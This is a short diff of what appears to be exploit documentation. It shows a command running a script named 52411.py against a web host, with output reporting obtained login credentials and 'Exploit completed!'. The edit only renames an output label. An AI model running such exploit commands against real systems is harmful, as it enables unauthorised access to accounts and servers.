@@ -80,7 +80,7 @@ python3 52411.py --url http://teams.onlyrands.com -v
 ==================================================
 Username: ibrahimsql
 Password: ibrahimsql
-Login URL: http://teams.onlyrands.com/login.html
+Logged in URL: http://teams.onlyrands.com/login.html
 ==================================================
 [+] Exploit completed!
 ```
